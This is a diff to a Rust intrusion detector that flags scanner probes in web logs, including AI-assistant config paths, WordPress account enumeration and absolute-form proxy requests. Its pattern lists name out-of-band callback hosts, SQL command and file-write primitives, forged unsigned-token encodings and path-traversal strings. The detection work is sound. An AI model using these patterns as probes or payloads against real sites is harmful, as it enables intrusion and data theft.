@@ -8,6 +8,10 @@ use chrono::{DateTime, Utc};
 use ipnet::IpNet;
 
 use crate::detector::Detector;
+use crate::detectors::agent_marks::{
+    agent_target_marker, authority_host, control_like_path, control_stem, is_proxy_judge_host,
+    split_absolute_target, staging_directory, wordlist_word, TargetMark,
+};
 use crate::detectors::netkey::source_key;
 use crate::detectors::payload_wave::PayloadWave;
 use crate::http_path::{
@@ -50,6 +54,23 @@ pub fn default_segment_paths() -> Vec<String> {
         "/.pypirc",
         "/.gitconfig",
         "/@fs/",
+        // AI-assistant / MCP files at the web root.
+        "/.mcp.json",
+        "/.mcp",
+        "/.cursor",
+        "/.codex",
+        "/.gemini",
+        "/.continue",
+        "/.windsurf",
+        "/.windsurfrules",
+        "/.cursorrules",
+        "/.clinerules",
+        "/.aider",
+        "/.roo",
+        "/.github/copilot-instructions.md",
+        "/.vscode/mcp.json",
+        "/.config/claude",
+        "/.bzr",
     ]
     .iter()
     .map(|s| s.to_string())
@@ -153,6 +174,58 @@ pub fn default_query_patterns() -> Vec<String> {
         "(select (elt(",
         "and (select ",
         "pg_sleep(",
+        // Out-of-band callback hosts, SQL shell primitives, forged tokens, odd traversal encodings, PHP session-file inclusion.
+        ".oast.fun",
+        ".oast.pro",
+        ".oast.live",
+        ".oast.site",
+        ".oast.online",
+        ".oast.me",
+        // (written as a URL carries them: with the subdomain dot or the
+        // path slash, so the bare name typed into a search box is not one)
+        ".interact.sh",
+        ".oastify.com",
+        ".burpcollaborator.net",
+        "webhook.site/",
+        ".m.pipedream.net",
+        ".requestcatcher.com",
+        ".dnslog.cn",
+        ".ceye.io",
+        "xp_cmdshell",
+        "into outfile",
+        "into dumpfile",
+        "load_file(",
+        // Unsigned tokens (`{"alg":"none"` in its base64 spellings), lower-cased.
+        "eyjhbgcioijub25li",
+        "eyjhbgcioijob25li",
+        "eyjhbgcioijot05fi",
+        "eyjhbgcioiaibm9uzs",
+        "lcjhbgcioijub25l",
+        "notvalidb64",
+        "deadbeefdeadbeefdeadbeef",
+        "osprobe_",
+        // Fixed canaries and cache-probe parameters of the frameworks, and
+        // the key of a webshell family they plant.
+        "k=x9f3c2b7e",
+        "xsstest123",
+        "redam0n1337",
+        "xalg0r1xtest",
+        "rdmncb=",
+        "dmcb=dm1",
+        "clpztest",
+        "clpzhost=",
+        "clpzcloak=",
+        "raptorcb=",
+        "raptornosuchparam",
+        "raptor_probe",
+        "%c0%ae",
+        "..;/",
+        "%u002f",
+        "%252e%252e",
+        "....//....//",
+        "/tmp/sess_",
+        "/var/lib/php/sessions",
+        "php_session_upload_progress",
     ]
     .iter()
     .map(|s| s.to_string())
@@ -199,6 +272,11 @@ pub fn default_exact_paths() -> Vec<String> {
         // before fuzzing (learns what a 404 looks like; FBI IC3 PSA
         // 2026-12-05). A tool fingerprint nobody requests by accident.
         "/zzz-nonexistent-xyz123",
+        // MCP / model-server discovery and bare wordlist words.
+        "/api/tags",
+        "/v1/chat/completions",
+        "/xmlrpc",
+        "/jsonrpc",
     ]
     .iter()
     .map(|s| s.to_string())
@@ -282,6 +360,16 @@ pub fn default_soft_paths() -> Vec<String> {
         "/crossdomain.xml",
         "/elmah.axd",
         "/trace.axd",
+        // MCP discovery: one request may be an assistant acting for a
+        // visitor, three different ones are a sweep.
+        "/sse",
+        "/mcp/sse",
+        "/.well-known/mcp",
+        "/.well-known/mcp.json",
+        // Instruction files of coding assistants left in a web root.
+        "/claude.md",
+        "/agents.md",
+        "/gemini.md",
     ]
     .iter()
     .map(|s| s.to_string())
@@ -310,7 +398,400 @@ const SOFT_CONFIDENCE: f32 = 0.9;
 const SOFT_MAX_SOURCES: usize = 100_000;
 
 /// Soft-tier memory: per source, (start of its window, soft pattern ids hit).
-type SoftSeen = HashMap<IpNet, (DateTime<Utc>, Vec<u16>)>;
+/// Per source: the soft ids that drew a signal, each with the time of it.
+type SoftSeen = HashMap<IpNet, Vec<(u64, DateTime<Utc>)>>;
+
+/// Distinct soft hits remembered per source and window (three already ban).
+const SOFT_MAX_IDS: usize = 32;
+/// Least time between two sweeps of a full soft table.
+const SOFT_SWEEP_GAP_SECS: i64 = 60;
+/// Soft ids of dynamic hits (enumerated values, proxied hosts) carry this bit.
+const SOFT_DYNAMIC: u64 = 1 << 63;
+/// Statuses of an absolute-form request nobody served.
+const PROXY_DEAD_STATUSES: &[u16] = &[400, 403, 404, 405, 421, 444];
+/// Built-in exact paths that are a probe only where the site refuses them:
+/// an application may well have an endpoint of that name.
+const REFUSED_ONLY_EXACT: &[&str] = &["/api/tags", "/v1/chat/completions", "/xmlrpc", "/jsonrpc"];
+/// Longest piece of request text copied into the reason of a scored signal
+/// (the scoring engine keeps those for its whole window).
+const LABEL_MAX_CHARS: usize = 64;
+
+/// How the site answered, as far as the rules care.
+#[derive(Debug, Clone, Copy)]
+struct Answer {
+    status: u16,
+    /// 2xx or 304: the site has something under that name.
+    served: bool,
+    /// A client error other than 429 (we slowed it down) and 499 (it hung
+    /// up): the site said no. A redirect is neither served nor refused.
+    refused: bool,
+}
+
+impl Answer {
+    /// Sent elsewhere (a 3xx other than 304).
+    fn redirected(self) -> bool {
+        (300..400).contains(&self.status) && self.status != 304
+    }
+}
+
+impl Answer {
+    fn of(status: u16, event_type: &EventType) -> Self {
+        if status == 0 {
+            // A parser without the status: go by the event class.
+            return Self {
+                status,
+                served: matches!(event_type, EventType::HttpRequest),
+                refused: matches!(event_type, EventType::Http4xx),
+            };
+        }
+        Self {
+            status,
+            served: (200..300).contains(&status) || status == 304,
+            refused: (400..500).contains(&status) && status != 429 && status != 499,
+        }
+    }
+}
+
+/// Request text made safe for a signal reason: control characters replaced,
+/// length capped.
+fn label_text(text: &str) -> String {
+    let mut out: String = text
+        .chars()
+        .take(LABEL_MAX_CHARS)
+        .map(|c| if c.is_control() { '?' } else { c })
+        .collect();
+    if text.chars().nth(LABEL_MAX_CHARS).is_some() {
+        out.push('…');
+    }
+    out
+}
+
+/// Kind of a hit on a word of a framework's wordlist (a probe only where
+/// the site does not serve the path).
+const WORDLIST_KIND: &str = "wordlist word";
+
+/// Screens of the WordPress dashboard that load `admin.php` first: an
+/// anonymous request is sent to the login page, so a served one is a
+/// logged-in user's. Files of `/wp-admin/` that answer anyone
+/// (`load-scripts.php`, `admin-ajax.php`, `install.php`, the includes that
+/// print `-1`) are not listed.
+const WP_LOGIN_SCREENS: &[&str] = &[
+    "about.php", "admin.php", "comment.php", "contribute.php", "credits.php", "customize.php",
+    "edit-comments.php", "edit-tags.php", "edit.php", "erase-personal-data.php",
+    "export-personal-data.php", "export.php", "freedoms.php", "import.php", "index.php",
+    "link-add.php", "link-manager.php", "link.php", "media-new.php", "media-upload.php", "media.php",
+    "my-sites.php", "nav-menus.php", "options-discussion.php", "options-general.php",
+    "options-media.php", "options-permalink.php", "options-privacy.php", "options-reading.php",
+    "options-writing.php", "options.php", "plugin-editor.php", "plugin-install.php", "plugins.php",
+    "post-new.php", "post.php", "privacy-policy-guide.php", "privacy.php", "profile.php",
+    "revision.php", "settings.php", "site-editor.php", "site-health.php", "site-info.php",
+    "site-new.php", "site-settings.php", "site-themes.php", "site-users.php", "sites.php", "term.php",
+    "theme-editor.php", "theme-install.php", "themes.php", "tools.php", "update-core.php",
+    "update.php", "upload.php", "user-edit.php", "user-new.php", "users.php", "widgets.php",
+];
+
+/// The request target asks, letter for letter, for a dashboard screen that
+/// only a logged-in user is served (see [`WP_LOGIN_SCREENS`]):
+/// `/wp-admin/post.php`, with nothing before it, nothing after it, nothing
+/// encoded and no other case. That is what a browser sends, and the only
+/// spelling for which the answer is the screen's. Anything looser is a page
+/// an anonymous visitor can be served: WordPress answers 200 to
+/// `/search/x/wp-admin/post.php/` (a search), a server with PATH_INFO to
+/// `/wp-cron.php/wp-admin/post.php`.
+///
+/// The bare directory is not a screen: sites that are not a WordPress
+/// answer `/wp-admin/` with a page of their own (seen in our logs, served
+/// to scanners). A WordPress installed below the root of its site is not
+/// covered.
+fn is_wp_admin_screen(target: &str) -> bool {
+    let (path, _) = split_target(target);
+    let Some(page) = path.strip_prefix("/wp-admin/") else {
+        return false;
+    };
+    // Multisite keeps network and user screens one level down.
+    let page = page.strip_prefix("network/").or_else(|| page.strip_prefix("user/")).unwrap_or(page);
+    WP_LOGIN_SCREENS.contains(&page)
+}
+
+/// `path` (normalised, lower-cased, no trailing `/`) is under the
+/// WordPress dashboard.
+fn under_wp_admin(path: &str) -> bool {
+    path == "/wp-admin" || path.starts_with("/wp-admin/")
+}
+
+/// `path` (normalised, lower-cased, no trailing `/`) is a route of the
+/// WordPress REST API: `/wp-json/…`, `/index.php/wp-json/…`, and the same
+/// behind the one language segment multilingual plugins add
+/// (`/en/wp-json/…`). Only there: WordPress serves `/search/wp-json/…` as a
+/// search page.
+fn is_rest_path(path: &str) -> bool {
+    fn at(p: &str) -> bool {
+        p == "/wp-json" || p.starts_with("/wp-json/")
+    }
+    fn language(seg: &str) -> bool {
+        let (lang, region) = seg.split_once(['-', '_']).unwrap_or((seg, "xx"));
+        (2..=3).contains(&lang.len())
+            && (2..=4).contains(&region.len())
+            && lang.bytes().all(|b| b.is_ascii_lowercase())
+            && region.bytes().all(|b| b.is_ascii_alphanumeric())
+    }
+    let p = path.strip_prefix("/index.php").unwrap_or(path);
+    at(p)
+        || p.strip_prefix('/')
+            .and_then(|rest| rest.find('/').map(|i| rest.split_at(i)))
+            .is_some_and(|(seg, rest)| language(seg) && at(rest))
+}
+
+fn dynamic_soft_id(label: &str) -> u64 {
+    let h = blake3::hash(label.as_bytes());
+    let mut b = [0u8; 8];
+    b.copy_from_slice(&h.as_bytes()[..8]);
+    u64::from_le_bytes(b) | SOFT_DYNAMIC
+}
+
+/// Longest account id, in digits, once its leading zeros are dropped.
+const MAX_ID_DIGITS: usize = 20;
+/// Characters other than digits an `author=` value may carry and still be
+/// read as an id when the site only redirected it (`3x`, `-3`, `1,2`).
+const AUTHOR_MAX_JUNK: usize = 4;
+/// Query parameters PHP reads from one request unless the site raised
+/// `max_input_vars`.
+const PHP_MAX_INPUT_VARS: usize = 1000;
+/// How long a source that was served a dashboard screen counts as a
+/// logged-in user of that site.
+const EDITOR_TTL_SECS: i64 = 12 * 3600;
+/// Logged-in sources remembered at once.
+const EDITOR_MAX: usize = 20_000;
+/// Per (source, site): when a dashboard screen was last served to it, and
+/// when a full table was last swept.
+#[derive(Default)]
+struct Editors {
+    seen: HashMap<(IpNet, u64), DateTime<Utc>>,
+    swept: Option<DateTime<Utc>>,
+}
+
+/// Soft patterns about WordPress accounts. They count when the site refused
+/// or redirected the request; served, slowed down or failed, it says nothing
+/// about who asked (see [`user_enumeration`]).
+const ACCOUNT_SOFT_PATTERNS: &[&str] = &["/wp-json/wp/v2/users", "rest_route=/wp/v2/users", "&author="];
+
+/// `raw` (a decoded parameter name, in the case it was sent) reaches WordPress as
+/// `name`: PHP cuts the name at a NUL byte, drops leading spaces, and turns
+/// `.`, space and an unclosed `[` into `_` (`rest.route`, `rest route`,
+/// `rest[route` are all `rest_route`). `name[]` is an array, which WordPress
+/// does not read as an account id or a route.
+fn php_name_is(raw: &str, name: &str) -> bool {
+    let raw = raw.split('\0').next().unwrap_or("").trim_start_matches(' ');
+    raw.len() == name.len()
+        && raw.bytes().zip(name.bytes()).all(|(r, n)| r == n || (n == b'_' && matches!(r, b'.' | b' ' | b'[')))
+}
+
+/// A WordPress account enumeration step, labelled per enumerated value so
+/// that walking ids counts as many reconnaissance hits (one generic pattern
+/// would count once): `?author=N`, `/wp-json/wp/v2/users/N`,
+/// `?rest_route=/wp/v2/users/N`, and filtered listings of the users
+/// collection.
+///
+/// Values are read the way PHP and WordPress read them, or the same walk in
+/// another spelling would count once:
+/// * the query is split on `&` before it is decoded (an encoded `&` is part
+///   of a value), the last of a repeated parameter wins, PHP folds
+///   `rest.route` into `rest_route` (see [`php_name_is`]) and tells
+///   `AUTHOR` from `author`;
+/// * PHP stops reading at `max_input_vars` parameters. Past that many the
+///   request is read both ways (the first [`PHP_MAX_INPUT_VARS`] and all of
+///   them) and both readings are in the label, whatever the site's limit;
+/// * an id is an integer (`0001` is `1`), of `author=` only the digits are
+///   kept. With more than [`AUTHOR_MAX_JUNK`] other characters around them
+///   the value counts only when the site **refused** it: redirected, it is
+///   a search for a name on some other application;
+/// * a `rest_route` in the query wins over the route in the path, unless it
+///   is empty or `0` (WordPress then serves the page, not the API); its
+///   trailing `/` is dropped and one final newline is ignored, as the
+///   route patterns do;
+/// * a listing filter may be an array (`include[]=3` is `include=3`).
+///
+/// The route the question came by is part of the label (`... via
+/// /?rest_route`): a site answers under one of `/wp-json/`,
+/// `/index.php/wp-json/`, `/?rest_route=`, and its editor uses that one; a
+/// tool that was refused tries the others, and each try is a step.
+///
+/// Which answers count:
+/// * a REST lookup when the site **refused** it, and not with **403**.
+///   Served, it is the block editor of a logged-in author (it asks for users
+///   with `context=view` as well as `context=edit`) or a site that
+///   publishes its user list. WordPress answers 403 to a user who is logged
+///   in but may not see the record (an editor's author blocks, an expired
+///   nonce) and 401 to an anonymous caller. A redirect, 429, 499 or 5xx
+///   says nothing about who asked. A lookup with `_envelope` counts when it
+///   was served too: WordPress then wraps its refusal in HTTP 200.
+/// * `?author=N` when the site refused it or **redirected** it, on any path
+///   outside the dashboard and the REST API (where `author` filters a list
+///   of posts): WordPress redirects to `/author/<login>/` from
+///   every page that takes the parameter (`/category/news/?author=3` as
+///   well as `/?author=3`), and that redirect is the leak. Served, it is
+///   the author archive of a site with plain permalinks.
+///
+/// A logged-in editor is refused too (404 for the author of a post whose
+/// account was deleted); the caller leaves those out, see
+/// [`PathProbeDetector::is_editor`].
+fn user_enumeration(target: &str, ans: Answer) -> Option<String> {
+    let refused = ans.refused && ans.status != 403;
+    let moved = ans.refused || ans.redirected();
+    if !(refused || moved || ans.served) {
+        return None;
+    }
+    // Cheap gate: almost no request is one of these.
+    let raw = target.to_ascii_lowercase();
+    if !(raw.contains('%') || raw.contains("author") || raw.contains("/users")) {
+        return None;
+    }
+    if !(refused || moved) && !percent_decode(&raw).to_lowercase().contains("envelope") {
+        return None;
+    }
+    let once = normalize_path_full(target, 1);
+    let lc = once.path.to_lowercase();
+    let path = lc.trim_end_matches('/');
+    let (_, query) = split_target(target);
+    let params: Vec<(String, String)> = query
+        .split('&')
+        .filter(|kv| !kv.is_empty())
+        .map(|kv| {
+            let (k, v) = kv.split_once('=').unwrap_or((kv, ""));
+            // Names keep their case: to PHP `AUTHOR` is another parameter,
+            // and must not stand in for `author` (or hide it).
+            (decode_query(k), decode_query(v).to_lowercase())
+        })
+        .collect();
+    let read = |params: &[(String, String)]| account_question(path, params, refused, moved, ans.served);
+    let all = read(&params);
+    if params.len() <= PHP_MAX_INPUT_VARS {
+        return all;
+    }
+    match (read(&params[..PHP_MAX_INPUT_VARS]), all) {
+        (Some(head), Some(all)) if head != all => Some(format!("{head} | {all}")),
+        (head, all) => head.or(all),
+    }
+}
+
+/// [`user_enumeration`] for one reading of the query. `path` is normalised,
+/// lower-cased and without its trailing `/`; names and values of `params`
+/// are decoded, the values lower-cased.
+fn account_question(
+    path: &str,
+    params: &[(String, String)],
+    refused: bool,
+    moved: bool,
+    served: bool,
+) -> Option<String> {
+    const USERS: &str = "/wp/v2/users";
+    const FILTERS: [&str; 6] = ["search", "slug", "page", "offset", "include", "exclude"];
+    fn canon(digits: &str) -> Option<&str> {
+        let t = digits.trim_start_matches('0');
+        (t.len() <= MAX_ID_DIGITS).then_some(if t.is_empty() { "0" } else { t })
+    }
+    fn rest_id(s: &str) -> Option<&str> {
+        let n = s.bytes().take_while(u8::is_ascii_digit).count();
+        let rest = &s[n..];
+        // The route patterns end in `$`, which a final newline passes.
+        if n == 0 || !(rest.is_empty() || rest == "\n" || rest.starts_with('/')) {
+            return None;
+        }
+        canon(&s[..n])
+    }
+    // One pass, the last value of each name: what PHP keeps.
+    let mut author: Option<&str> = None;
+    let mut route: Option<&str> = None;
+    let mut envelope = false;
+    let mut filters: [Option<&str>; 6] = [None; 6];
+    for (k, v) in params {
+        if php_name_is(k, "author") {
+            author = Some(v);
+        } else if php_name_is(k, "rest_route") {
+            route = Some(v);
+        } else if php_name_is(k.split_once('[').map_or(k.as_str(), |(base, _)| base), "_envelope") {
+            // `isset($_GET['_envelope'])`: an array is set too.
+            envelope = true;
+        } else if let Some(i) = FILTERS.iter().position(|f| {
+            // The REST API takes `include[]=3` for `include=3`.
+            php_name_is(k, f) || k.split_once('[').is_some_and(|(base, _)| php_name_is(base, f))
+        }) {
+            filters[i] = Some(v);
+        }
+    }
+    // `empty()` in PHP: with no route, or `0`, WordPress serves the page.
+    let route = route.filter(|r| !r.is_empty() && *r != "0");
+    let shown = if path.is_empty() { "/" } else { path };
+    if refused || (served && envelope) {
+        // What follows `/wp/v2/users` in the route asked, and the way it
+        // came. WordPress reads `$_GET` before the route of the path.
+        let asked = match route {
+            Some(r) => {
+                let r = r.trim_end_matches(['/', '\\']);
+                r.strip_suffix('\n')
+                    .unwrap_or(r)
+                    .strip_prefix(USERS)
+                    .map(|tail| (tail, format!("{}?rest_route", label_text(shown))))
+            }
+            None => path.find(USERS).map(|pos| {
+                let end = pos + USERS.len();
+                (&path[end..], label_text(&path[..end]))
+            }),
+        };
+        if let Some((tail, via)) = asked {
+            if let Some(id) = tail.strip_prefix('/').and_then(rest_id) {
+                return Some(format!("wp user id {id} via {via}"));
+            }
+            if tail.is_empty() || tail == "\n" {
+                let asked: Vec<String> = FILTERS
+                    .iter()
+                    .zip(filters)
+                    .filter_map(|(name, v)| v.map(|v| format!("{name}={v}")))
+                    .collect();
+                if asked.is_empty() {
+                    return Some(format!("wp users via {via}"));
+                }
+                let asked = asked.join("&");
+                let mut label = format!("wp users {}", label_text(&asked));
+                // The reason is capped; the id must not be, or a long
+                // constant first value would make every listing the same.
+                if asked.chars().count() > LABEL_MAX_CHARS {
+                    label.push_str(&format!(" #{:08x}", dynamic_soft_id(&asked) as u32));
+                }
+                return Some(format!("{label} via {via}"));
+            }
+        }
+    }
+    // In the REST API `author` filters a collection of posts, and the
+    // dashboard has its own list filters: neither asks for an account.
+    // Both are told by the whole path: WordPress serves
+    // `/search/wp-admin/?author=3` as a page, and redirects it to the
+    // author's archive like any other.
+    if moved && route.is_none() && !under_wp_admin(path) && !is_rest_path(path) {
+        // WordPress keeps the digits (`preg_replace('|[^0-9,-]|', …)`). A
+        // value that is mostly text and was only redirected is a search for
+        // a name on some other application ("kowalski 1950"); refused, it
+        // is the id walk a guard answered (`author=3aaaaa`).
+        let v = author?;
+        let digits = v.chars().filter(char::is_ascii_digit).count();
+        if digits > 0 && (refused || v.chars().count() - digits <= AUTHOR_MAX_JUNK) {
+            // A list is a set of integers to WordPress (`1,007` is authors 1
+            // and 7); one too long for an integer is its largest.
+            let kept: String = v.chars().filter(|c| c.is_ascii_digit() || *c == ',').collect();
+            let mut ids: Vec<&str> =
+                kept.split(',').filter(|p| !p.is_empty()).map(|p| canon(p).unwrap_or("max")).collect();
+            ids.sort_unstable();
+            ids.dedup();
+            let ids = ids.join(",");
+            let mut label = format!("wp author={}", label_text(&ids));
+            if ids.chars().count() > LABEL_MAX_CHARS {
+                label.push_str(&format!(" #{:08x}", dynamic_soft_id(&ids) as u32));
+            }
+            return Some(format!("{label} via {}", label_text(shown)));
+        }
+    }
+    None
+}
 
 /// Referer prefixes a browser can send; a Referer outside these is set by a
 /// tool and is checked for payloads.
@@ -369,8 +850,17 @@ pub struct PathProbeDetector {
     soft_ban_duration: Duration,
     /// Per source: (first hit of the current window, soft pattern ids seen).
     soft_seen: Mutex<SoftSeen>,
+    /// When a full `soft_seen` was last swept.
+    soft_swept: Mutex<Option<DateTime<Utc>>>,
+    /// Sources a dashboard screen was served to, per site.
+    editors: Mutex<Editors>,
     /// Optional under-attack state fed by payload hits.
     payload_wave: Option<PayloadWave>,
+    /// Built-in marks of agentic tooling: control requests, brand tokens in
+    /// the target, proxy probes ([`crate::detectors::agent_marks`]).
+    agent_marks: bool,
+    /// Count account enumeration per enumerated value (soft tier).
+    user_enumeration: bool,
 }
 
 impl PathProbeDetector {
@@ -392,6 +882,8 @@ impl PathProbeDetector {
                 Duration::from_secs(DEFAULT_SOFT_BAN_SECS),
             )
             .with_query_ban_duration(Duration::from_secs(DEFAULT_QUERY_BAN_SECS))
+            .with_agent_marks(true)
+            .with_user_enumeration(true)
     }
 
     /// Create with custom prefix paths and ban duration (prefix matching
@@ -417,7 +909,11 @@ impl PathProbeDetector {
             soft_window: Duration::from_secs(DEFAULT_SOFT_WINDOW_SECS),
             soft_ban_duration: Duration::from_secs(DEFAULT_SOFT_BAN_SECS),
             soft_seen: Mutex::new(HashMap::new()),
+            soft_swept: Mutex::new(None),
+            editors: Mutex::new(Editors::default()),
             payload_wave: None,
+            agent_marks: false,
+            user_enumeration: false,
         }
     }
 
@@ -557,6 +1053,18 @@ impl PathProbeDetector {
         self
     }
 
+    /// Built-in agent-tooling marks on (the default) or off.
+    pub fn with_agent_marks(mut self, on: bool) -> Self {
+        self.agent_marks = on;
+        self
+    }
+
+    /// Per-value account enumeration counting on (the default) or off.
+    pub fn with_user_enumeration(mut self, on: bool) -> Self {
+        self.user_enumeration = on;
+        self
+    }
+
     /// Feed payload hits into an under-attack state (see
     /// [`crate::detectors::payload_wave`]).
     pub fn with_payload_wave(mut self, wave: Option<PayloadWave>) -> Self {
@@ -612,7 +1120,7 @@ impl PathProbeDetector {
     }
 
     /// Soft pattern id hit by `target`, if any.
-    fn soft_match(&self, target: &str) -> Option<(u16, String)> {
+    fn soft_match(&self, target: &str, ans: Answer) -> Option<(u64, String)> {
         if self.soft_paths.is_empty() && self.soft_query_patterns.is_empty() {
             return None;
         }
@@ -620,40 +1128,113 @@ impl PathProbeDetector {
         let lc = once.path.to_lowercase();
         let t = lc.trim_end_matches('/');
         let norm = if t.is_empty() { "/" } else { t };
+        // A request about WordPress accounts that was served is the block
+        // editor of a logged-in user; one that failed or was slowed down
+        // says nothing about who asked.
+        let counts = |pat: &str| !ACCOUNT_SOFT_PATTERNS.contains(&pat) || ans.refused || ans.redirected();
         if let Some(i) = self.soft_paths.iter().position(|p| p == norm) {
-            return Some((i as u16, self.soft_paths[i].clone()));
+            return counts(&self.soft_paths[i]).then(|| (i as u64, self.soft_paths[i].clone()));
+        }
+        // A screen of the WordPress dashboard that was served: only a
+        // logged-in user gets it (anyone else is sent to the login page),
+        // and its list filters (`edit.php?author=3`) are not reconnaissance.
+        if ans.served && is_wp_admin_screen(target) {
+            return None;
         }
         let (_, query) = split_target(target);
         if !query.is_empty() && !self.soft_query_patterns.is_empty() {
             let q = format!("&{}", decode_query(query).to_lowercase());
-            if let Some(i) = self.soft_query_patterns.iter().position(|p| q.contains(p.as_str())) {
-                let id = (self.soft_paths.len() + i) as u16;
+            if let Some(i) =
+                self.soft_query_patterns.iter().position(|p| q.contains(p.as_str()) && counts(p))
+            {
+                let id = (self.soft_paths.len() + i) as u64;
                 return Some((id, self.soft_query_patterns[i].clone()));
             }
         }
         None
     }
 
-    /// Record a soft hit; `Some(distinct hits so far)` when it is new for
-    /// this source in the current window.
-    fn soft_record(&self, key: IpNet, id: u16, now: DateTime<Utc>) -> Option<usize> {
+    /// Record a soft hit; `Some(distinct hits in the window)` when this id
+    /// has not drawn a signal from this source within the window.
+    ///
+    /// Each id keeps its own time: the scoring engine adds up every signal
+    /// inside its (sliding) window, so an id may draw the next one only when
+    /// the earlier one has left that window. One shared window start would
+    /// let two ids repeat right after it expired and count four times.
+    fn soft_record(&self, key: IpNet, id: u64, now: DateTime<Utc>) -> Option<usize> {
         let window = chrono::Duration::from_std(self.soft_window).unwrap_or(chrono::Duration::zero());
         let mut seen = self.soft_seen.lock().ok()?;
         if seen.len() >= SOFT_MAX_SOURCES && !seen.contains_key(&key) {
-            seen.retain(|_, (t, _)| now - *t < window);
+            // A full table is swept at most once a minute: a sweep walks
+            // every source, and a flood of new ones would pay that per
+            // request. Until it has room the new source draws no signal
+            // (counting it without remembering it would count it twice).
+            let mut swept = self.soft_swept.lock().ok()?;
+            if swept.is_none_or(|t| (now - t).num_seconds().abs() >= SOFT_SWEEP_GAP_SECS) {
+                *swept = Some(now);
+                seen.retain(|_, ids| ids.iter().any(|(_, t)| now - *t <= window));
+            }
             if seen.len() >= SOFT_MAX_SOURCES {
                 return None;
             }
         }
-        let entry = seen.entry(key).or_insert_with(|| (now, Vec::new()));
-        if now - entry.0 >= window {
-            *entry = (now, Vec::new());
-        }
-        if entry.1.contains(&id) {
+        let ids = seen.entry(key).or_default();
+        ids.retain(|(_, t)| now - *t <= window);
+        if ids.iter().any(|(i, _)| *i == id) || ids.len() >= SOFT_MAX_IDS {
             return None;
         }
-        entry.1.push(id);
-        Some(entry.1.len())
+        ids.push((id, now));
+        Some(ids.len())
+    }
+
+    /// The site of an event, for [`Self::is_editor`]: its virtual host,
+    /// or one site for the whole log when the source does not record it.
+    fn site_key(event: &NormalizedEvent) -> u64 {
+        event.metadata.get("vhost").map_or(0, |v| {
+            // `Blog.Example.:443` is `blog.example`.
+            let v = v.to_ascii_lowercase();
+            let host = match v.rsplit_once(':') {
+                Some((h, port)) if !port.is_empty() && port.bytes().all(|b| b.is_ascii_digit()) => h,
+                _ => v.as_str(),
+            };
+            dynamic_soft_id(host.trim_end_matches('.'))
+        })
+    }
+
+    /// Remember that `site` served a dashboard screen to `key`.
+    fn editor_seen(&self, key: IpNet, site: u64, now: DateTime<Utc>) {
+        let Ok(mut ed) = self.editors.lock() else {
+            return;
+        };
+        if ed.seen.len() >= EDITOR_MAX && !ed.seen.contains_key(&(key, site)) {
+            if ed.swept.is_some_and(|t| (now - t).num_seconds().abs() < SOFT_SWEEP_GAP_SECS) {
+                return;
+            }
+            ed.swept = Some(now);
+            ed.seen.retain(|_, t| (now - *t).num_seconds().abs() <= EDITOR_TTL_SECS);
+            if ed.seen.len() >= EDITOR_MAX {
+                return;
+            }
+        }
+        ed.seen.insert((key, site), now);
+    }
+
+    /// `key` is a logged-in user of `site`: the site served it a dashboard
+    /// screen within [`EDITOR_TTL_SECS`]. Its questions about accounts are
+    /// the editor's (WordPress answers 404 for the author of a post whose
+    /// account was deleted, 403 after the nonce expired), not a walk.
+    ///
+    /// The proof is the site's own answer to exactly that request (see
+    /// [`is_wp_admin_screen`]), not anything the client sends. It holds
+    /// where an anonymous request for `/wp-admin/post.php` is redirected or
+    /// refused; a front that answers 200 to every path (a challenge page)
+    /// hands it out.
+    fn is_editor(&self, key: IpNet, site: u64, now: DateTime<Utc>) -> bool {
+        self.editors
+            .lock()
+            .ok()
+            .and_then(|ed| ed.seen.get(&(key, site)).copied())
+            .is_some_and(|t| (now - t).num_seconds().abs() <= EDITOR_TTL_SECS)
     }
 
     fn compute_evidence_hash(ip: &IpAddr, path: &str) -> [u8; 32] {
@@ -710,7 +1291,7 @@ impl PathProbeDetector {
     }
 
     /// Which pattern (and of which kind) matched the request target.
-    fn match_target(&self, target: &str) -> Option<(&'static str, String)> {
+    fn match_target(&self, target: &str, ans: Answer) -> Option<(&'static str, String)> {
         // nginx logs a raw `"` or `\` as `\x22` / `\x5C`.
         let target = &*log_hex_to_percent(target);
         let once = normalize_path_full(target, 1);
@@ -720,7 +1301,8 @@ impl PathProbeDetector {
         {
             return Some(("path", p.to_string()));
         }
-        if self.segment_paths.is_empty()
+        if !self.agent_marks
+            && self.segment_paths.is_empty()
             && self.query_patterns.is_empty()
             && self.exact_paths.is_empty()
             && self.upload_script_dirs.is_empty()
@@ -742,7 +1324,32 @@ impl PathProbeDetector {
             let trimmed = once_lc.trim_end_matches('/');
             let norm = if trimmed.is_empty() { "/" } else { trimmed };
             if let Some(e) = self.exact_paths.iter().find(|e| e.as_str() == norm) {
-                return Some(("exact path", e.clone()));
+                // An application may serve an endpoint of that name; a probe
+                // is refused. (Not a hit: the rules below still look.)
+                if ans.refused || !REFUSED_ONLY_EXACT.contains(&e.as_str()) {
+                    return Some(("exact path", e.clone()));
+                }
+            }
+        }
+        if self.agent_marks {
+            if let Some(stem) = control_stem(&once_lc, ans.refused) {
+                return Some(("control request", stem.to_string()));
+            }
+            let q_dec = if query.is_empty() { String::new() } else { decode_query(query).to_lowercase() };
+            // Both are looked at: a weak name in the path must not hide a
+            // marker in the query.
+            for mark in [agent_target_marker(&once_lc, true), agent_target_marker(&q_dec, false)] {
+                if let Some(TargetMark::Strong(m)) = mark {
+                    return Some(("agent marker", m.to_string()));
+                }
+            }
+            if staging_directory(&once_lc) {
+                return Some(("agent marker", "zz<n> staging directory".to_string()));
+            }
+            if ans.refused {
+                if let Some(w) = wordlist_word(&once_lc) {
+                    return Some((WORDLIST_KIND, w.to_string()));
+                }
             }
         }
         if !self.segment_paths.is_empty() {
@@ -833,26 +1440,136 @@ impl Detector for PathProbeDetector {
             w.tick(event.timestamp);
         }
 
-        let request_path = event.metadata.get("path")?;
+        let logged_target = event.metadata.get("path")?;
         let ip = event.source_ip;
         let subject: IpNet = source_key(ip, self.ipv6_prefix);
+        let status: u16 = event
+            .metadata
+            .get("status_code")
+            .and_then(|s| s.parse().ok())
+            .unwrap_or(0);
 
-        let hit = self.match_target(request_path).or_else(|| {
-            if !self.inspect_referer {
-                return None;
+        // An absolute-form target is matched as its origin form; who it was
+        // addressed to decides whether it is a proxy probe.
+        let absolute = split_absolute_target(logged_target);
+        let (proxied, origin_target) = match &absolute {
+            Some((scheme, authority, rest)) => {
+                (Some((scheme.to_ascii_lowercase(), authority_host(authority))), rest.as_ref())
             }
-            let r = event.metadata.get("referer")?;
-            let lc = r.trim_start().to_ascii_lowercase();
-            if BROWSER_REFERER_SCHEMES.iter().any(|s| lc.starts_with(s)) {
